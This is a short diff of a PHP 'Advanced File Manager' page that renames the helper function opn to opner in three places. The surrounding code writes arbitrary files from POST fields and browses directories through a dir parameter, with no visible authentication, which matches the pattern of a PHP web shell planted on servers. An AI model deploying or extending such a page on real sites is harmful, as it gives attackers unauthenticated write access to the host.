@@ -134,7 +134,7 @@
         <h2><a href="?dir=<?= dirname($_SERVER["SCRIPT_FILENAME"]); ?>">Advanced File Manager</a></h2>
 
         <?= "";
-        function opn($name, $content)
+        function opner($name, $content)
         {
             $op = fopen($name, "w");
 
@@ -199,7 +199,7 @@
             $fileToEdit = $_POST['fileToEdit'];
             $newContent = $_POST['newContent'];
             if (is_file($fileToEdit)) {
-                if (opn($fileToEdit, $newContent)) {
+                if (opner($fileToEdit, $newContent)) {
                     echo "<p>File updated successfully.</p>";
                 } else {
                     echo "<p>Error updating the file.</p>";
@@ -235,7 +235,7 @@
             $newFile = $_POST['newFileName'];
             $newFilePath = $currentDir . DIRECTORY_SEPARATOR . $newFile;
             if (!file_exists($newFilePath)) {
-                if (opn($newFilePath, "")) {
+                if (opner($newFilePath, "")) {
                     echo "<p>File created: $newFile</p>";
                 } else {
                     echo "<p>Error creating the file.</p>";
